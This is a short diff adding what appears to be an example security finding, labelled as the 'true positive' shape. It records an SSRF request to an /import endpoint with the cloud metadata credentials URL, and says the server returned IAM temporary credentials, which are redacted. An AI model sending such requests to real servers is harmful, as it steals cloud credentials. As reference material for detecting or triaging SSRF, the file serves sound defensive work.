@@ -1,0 +1,8 @@
+$ POST /import url=http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+HTTP/1.1 200 OK
+
+(request accepted; see the collaborator capture below)
+
+--- TP SHAPE ---
+the server-side fetch returned the IAM role's temporary credentials (AccessKeyId/SecretAccessKey redacted in evidence), proving metadata reached via the sink.
